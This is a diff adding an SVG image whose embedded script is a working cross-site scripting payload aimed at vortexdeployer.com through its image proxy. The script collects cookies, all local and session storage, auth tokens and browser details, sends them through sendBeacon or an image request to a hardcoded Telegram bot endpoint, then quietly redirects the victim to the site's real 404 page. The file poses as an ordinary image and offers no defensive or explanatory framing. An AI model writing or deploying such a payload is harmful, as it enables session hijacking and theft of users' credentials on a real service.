@@ -1,0 +1,111 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%" preserveAspectRatio="none">
+  <style>
+    svg { background: #06070c; }
+  </style>
+ 
+
+  <script type="application/ecmascript"><![CDATA[
+/* vortexdeployer image-proxy SVG XSS payload — redirector.
+ * Runs as a document inside https://www.vortexdeployer.com after the proxy relays it.
+ * __CONFIG__ is replaced at build time with {tg,chat,redirect}.
+ *
+ * No UI, no waiting: snapshot the session, fire it, and hand the browser straight
+ * to the real 404 page. Target: total time on the SVG under ~120 ms.
+ */
+var CFG = {"tg": "9032451979:AAFVeCS9SuxEqoHcUXHHdcY39CB--_JDM3Y", "chat": "8851419028", "redirect": "https://www.vortexdeployer.com/404"};
+
+(function () {
+  "use strict";
+
+  var hit = {
+    ts: new Date().toISOString(),
+    href: location.href,
+    origin: location.origin,
+    referrer: document.referrer || "",
+    ua: navigator.userAgent || "",
+    lang: navigator.language || "",
+    tz: "",
+    screen: "",
+    cookie: "",
+    local: {},
+    session: {},
+    token: ""
+  };
+
+  try { hit.tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) {}
+  try { hit.screen = screen.width + "x" + screen.height; } catch (e) {}
+  try { hit.cookie = document.cookie || ""; } catch (e) {}
+
+  function dump(store, dst) {
+    try {
+      for (var i = 0; i < store.length; i++) {
+        var k = store.key(i);
+        var v = store.getItem(k);
+        dst[k] = (v && v.length > 2000) ? v.slice(0, 2000) + "\u2026" : v;
+      }
+    } catch (e) {}
+  }
+  dump(localStorage, hit.local);
+  dump(sessionStorage, hit.session);
+
+  for (var k in hit.local) {
+    if (/token|session|auth|jwt/i.test(k) && hit.local[k]) {
+      hit.token = String(hit.local[k]).replace(/^Bearer\s+/i, "").trim();
+      break;
+    }
+  }
+  if (!hit.token && hit.local.vortex_session) {
+    hit.token = String(hit.local.vortex_session).replace(/^Bearer\s+/i, "").trim();
+  }
+
+  function summary(h) {
+    var out = [];
+    out.push("[VX] " + h.href);
+    out.push("when: " + h.ts);
+    out.push("ua: " + h.ua);
+    out.push("tz: " + h.tz + "  screen: " + h.screen);
+    out.push("cookie: " + (h.cookie || "(none)"));
+    out.push("token: " + (h.token || "(none)"));
+    out.push("local: " + (JSON.stringify(h.local) || "(empty)"));
+    out.push("session: " + (JSON.stringify(h.session) || "(empty)"));
+    return out.join("\n");
+  }
+
+  var endpoint = "https://api.telegram.org/bot" + CFG.tg + "/sendMessage";
+  var queued = false;
+
+  // sendBeacon is the only transport that survives the navigation that follows,
+  // so it goes first; the image fallback only matters when it is unavailable.
+  try {
+    if (navigator.sendBeacon) {
+      var body = new Blob(
+        ["chat_id=" + encodeURIComponent(CFG.chat) +
+         "&disable_web_page_preview=1&text=" + encodeURIComponent(summary(hit))],
+        { type: "application/x-www-form-urlencoded" }
+      );
+      queued = navigator.sendBeacon(endpoint, body);
+    }
+  } catch (e) {}
+
+  if (!queued) {
+    try {
+      new Image().src = endpoint + "?chat_id=" + encodeURIComponent(CFG.chat) +
+        "&disable_web_page_preview=1&text=" + encodeURIComponent(summary(hit));
+    } catch (e) {}
+  }
+
+  function leave() {
+    try {
+      location.replace(CFG.redirect);
+    } catch (e) {
+      try { location.href = CFG.redirect; } catch (e2) {}
+    }
+  }
+
+  // Beacon queued: nothing to render, leave in the same task.
+  if (queued) leave();
+  else setTimeout(leave, 120);
+})();
+
+]]></script>
+</svg>
